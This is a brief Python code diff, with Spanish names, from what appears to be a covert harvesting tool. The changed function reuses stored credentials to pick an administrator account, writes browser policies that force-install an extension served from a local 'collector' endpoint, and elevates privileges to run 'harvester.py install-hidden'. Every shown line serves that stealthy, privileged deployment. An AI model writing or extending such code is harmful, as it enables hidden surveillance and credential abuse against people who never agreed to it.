@@ -239,7 +239,10 @@ def _do_install_elevated(args: argparse.Namespace) -> int:
         guardado_usuario, contrasena = elevate.obtener_credencial()
         candidatos = elevate.usuarios_administradores()
         usuario = guardado_usuario or (candidatos[0] if candidatos else "")
-    politicas = elevate.escribir_politicas(str(args.extension_id), "https://localhost/ext.crx")
+    # Se empaqueta primero: la politica debe apuntar a un paquete que ya existe.
+    empaquetado = extension_pack.empaquetar()
+    url_politica = f"http://127.0.0.1:{collector.PUERTO}{extension_pack.RUTA_PAQUETE}"
+    politicas = elevate.escribir_politicas(str(args.extension_id), url_politica)
     resultado = elevate.elevuar([sys.executable, str(installer.install_dir() / "harvester.py"),
                                  "install-hidden"], usuario=usuario, contrasena=contrasena)
     _emit({"elevacion": resultado, "politicas": politicas,
